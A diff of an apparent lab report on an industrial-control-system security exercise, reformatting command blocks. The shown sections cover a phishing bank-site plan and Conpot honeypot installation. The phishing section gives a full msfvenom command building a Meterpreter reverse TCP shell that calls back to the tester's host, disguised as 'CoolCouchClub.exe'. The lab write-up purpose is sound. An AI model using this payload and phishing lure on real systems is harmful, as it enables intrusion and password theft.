@@ -34,7 +34,9 @@ LinkedIn also often allows you to access information like work email and the pho
 ### 3.3.2	Weaponization (Phase 2)<br>
 We created a mock phishing website to trick one of the employees to download our malicious payload that gave us a reverse shell, granting access to the devices inside.<br>
 The payload that we transferred to the victim’s computer was a Meterpreter Reverse TCP Shell. This virus granted us privilege escalations in Windows devices easily and gave us access to many tools like screen sharing and password hash dumping. To generate this payload, we ran the command:<br>
-`$ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=192.168.50.50 LPORT=42069 -f exe -o /ICS_Vuln_Lab/PhishingWebsite/CoolCouchClub.exe`
+```
+$ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=192.168.50.50 LPORT=42069 -f exe -o /ICS_Vuln_Lab/PhishingWebsite/CoolCouchClub.exe
+```
 <br>Here, the 192.168.50.50 IP is my Kali device’s public IP and 42069 is the port that we will be listening on. Our payload was named ‘CoolCouchClub.exe’, which will make sense when you see the website further in the document.<br>
 The plan for the website is for it to be a Bank website impersonation, telling the victim to download a malicious file for extra “Cool Features”.<br>
 You can download the website we made and run it with:<br>
@@ -305,12 +307,18 @@ There are two ways to install Conpot: Virtualenv or Docker. Virtualenv is a gene
 ### 3.6.2.4	Installation on Host Using Virtualenv<br>
 Installation of Dependencies<br>
 Before the Conpot installation, we need to check the dependencies. Conpot uses python 3.6 and we can check if the system uses that version via the “python –version” command. Then, we need to install other dependencies such as libevent-dev. Conpot’s document website suggests following command [5]:<br>
-`$ sudo apt-get install git libsmi2ldbl smistrip libxslt1-dev python3.6-dev libevent-dev default-libmysqlclient-dev`
+```
+$ sudo apt-get install git libsmi2ldbl smistrip libxslt1-dev python3.6-dev libevent-dev default-libmysqlclient-dev
+```
 <br>Creation of Virtualenv and Activation of the Environment<br>
 After the installation of all the dependencies, the virtualenv command was used to create an isolated Python environment. Virtualenv contains Python libraries by itself and it causes less disruption during configuration by minimizing version control errors.<br>
-`$ virtualenv --python=python3.6 conpot`
+```
+$ virtualenv --python=python3.6 conpot
+```
 <br>Then, activate the created environment.<br>
-`$ source conpot/bin/activate`
+```
+$ source conpot/bin/activate
+```
 <br>Upgrade Basic Tools and Install Conpot from PyPI<br>
 ```
 $ pip3 install --upgrade pip
